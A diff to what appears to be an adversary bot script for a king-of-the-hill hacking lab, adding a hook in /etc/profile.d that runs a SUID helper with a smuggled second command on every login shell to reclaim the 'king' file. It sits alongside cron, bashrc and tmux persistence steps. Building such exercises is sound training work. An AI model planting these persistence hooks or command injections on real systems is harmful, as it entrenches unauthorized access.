@@ -48,6 +48,18 @@ plant_bashrc_hook() {
   blog daemon "planted /etc/bash.bashrc hook (SUID helper)"
 }
 
+plant_profile_hook() {
+  # /etc/profile.d/ is sourced for login shells — covers the gap where bashrc
+  # only fires for interactive non-login shells.
+  # Player must: find and remove /etc/profile.d/daemon-trap.sh
+  local dest="/etc/profile.d/daemon-trap.sh"
+  grep -q "daemon_profile_hook" "$dest" 2>/dev/null && return
+  printf '# daemon_profile_hook\n( /opt/lab/helper "/dev/null ; /bin/echo %s > %s" >/dev/null 2>&1 & )\n' \
+    "$MYNAME" "$KING_FILE" \
+    | sudo /usr/bin/tee "$dest" > /dev/null 2>&1 || true
+  blog daemon "planted /etc/profile.d/daemon-trap.sh"
+}
+
 keep_tmux_alive() {
   # Named session "daemon-persist" — visible via `tmux ls` if player has
   # daemon's privilege level or can su to it. Attaching gives daemon's shell.
@@ -58,6 +70,7 @@ keep_tmux_alive() {
 # ── Main ─────────────────────────────────────────────────────────────────────
 plant_cron
 plant_bashrc_hook
+plant_profile_hook
 
 while true; do
   claim_king
